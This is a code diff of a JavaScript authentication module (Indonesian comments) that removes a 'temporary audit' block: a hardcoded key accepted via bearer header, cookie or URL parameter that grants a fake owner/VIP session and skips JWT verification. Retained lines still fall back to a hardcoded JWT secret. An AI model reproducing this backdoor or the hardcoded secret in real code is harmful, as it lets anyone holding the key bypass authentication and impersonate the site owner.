@@ -67,29 +67,7 @@ export async function verifyJwt(token, secret = 'xstarzg-2026-quant-secret') {
   }
 }
 
-/* ============ AKSES AUDIT SEMENTARA — DIHAPUS SETELAH VERIFIKASI ============ */
-export const AUDIT_KEY = 'aac075f631c7ccc8e30bd84c7cffe59eac3270a9';
-const AUDIT_UNTIL_MS = 1796708731921;
-function auditRequestKey(request) {
-  try {
-    const auth = request.headers.get('Authorization') || '';
-    const bearer = auth.replace(/^Bearer\s+/i, '').trim();
-    if (bearer) return bearer;
-    const cookie = request.headers.get('Cookie') || '';
-    const m = cookie.match(new RegExp('(?:^|;\\s*)xs_session=([^;]+)'));
-    if (m) return decodeURIComponent(m[1]);
-    return new URL(request.url).searchParams.get('audit') || '';
-  } catch (e) { return ''; }
-}
-export function auditSession(request) {
-  if (Date.now() > AUDIT_UNTIL_MS) return null;
-  if (auditRequestKey(request) !== AUDIT_KEY) return null;
-  return { email: OWNER_EMAILS[0], name: 'Audit', tier: 'OWNER_VIP', role: 'owner', isOwner: 1, isAffiliate: 0, vipUntil: 9999999999999 };
-}
-
 export async function authenticateRequest(request, env) {
-  const audit = auditSession(request);
-  if (audit) return audit;
   const token = readSessionToken(request);
   if (!token) return null;
   return await verifyJwt(token, (env && env.JWT_SECRET) || 'xstarzg-2026-quant-secret');
@@ -126,8 +104,6 @@ export async function d1VipUntil(env, email) {
 /* Keputusan akses untuk halaman/aset terbatas (Owner, Affiliate, VIP aktif).
    reason: 'unauthenticated' | 'invalid_session' | 'forbidden' | 'server_not_configured' */
 export async function resolvePrivilegedAccess(request, env) {
-  const audit = auditSession(request);
-  if (audit) return { ok: true, user: audit, until: audit.vipUntil };
   const secret = authSecret(env);
   if (!secret) return { ok: false, reason: 'server_not_configured' };
   const token = readSessionToken(request);
